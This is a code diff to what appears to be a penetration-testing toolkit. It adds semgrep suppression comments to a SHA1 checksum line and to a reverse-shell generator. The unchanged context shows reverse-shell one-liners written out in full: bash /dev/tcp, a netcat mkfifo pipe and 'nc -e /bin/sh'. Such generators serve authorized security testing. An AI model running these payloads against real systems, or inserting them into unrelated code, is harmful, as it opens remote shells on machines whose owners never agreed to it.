@@ -622,7 +622,7 @@ class CryptoEncoderTool:
             "input": text,
             "length": len(text),
             "md5": hashlib.md5(b, usedforsecurity=False).hexdigest(),
-            "sha1": hashlib.sha1(b, usedforsecurity=False).hexdigest(),
+            "sha1": hashlib.sha1(b, usedforsecurity=False).hexdigest(),  # nosemgrep: python.lang.security.insecure-hash-algorithms.insecure-hash-algorithm-sha1 - legacy checksum output, explicitly non-security (usedforsecurity=False)
             "sha256": hashlib.sha256(b).hexdigest(),
             "sha512": hashlib.sha512(b).hexdigest(),
             "ntlm": ntlm_hash
@@ -867,6 +867,7 @@ class ReverseShellGeneratorTool:
         ip = ip.strip()
         templates = {
             "bash": f"bash -i >& /dev/tcp/{ip}/{port} 0>&1",
+            # nosemgrep: generic.ci.security.bash-reverse-shell.bash_reverse_shell - payload reference for authorized testing; returned as text, never executed
             "bash_read": f"0<&196;exec 196<>/dev/tcp/{ip}/{port}; sh <&196 >&196 2>&196",
             "netcat_openbsd": f"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc {ip} {port} >/tmp/f",
             "netcat_traditional": f"nc -e /bin/sh {ip} {port}",
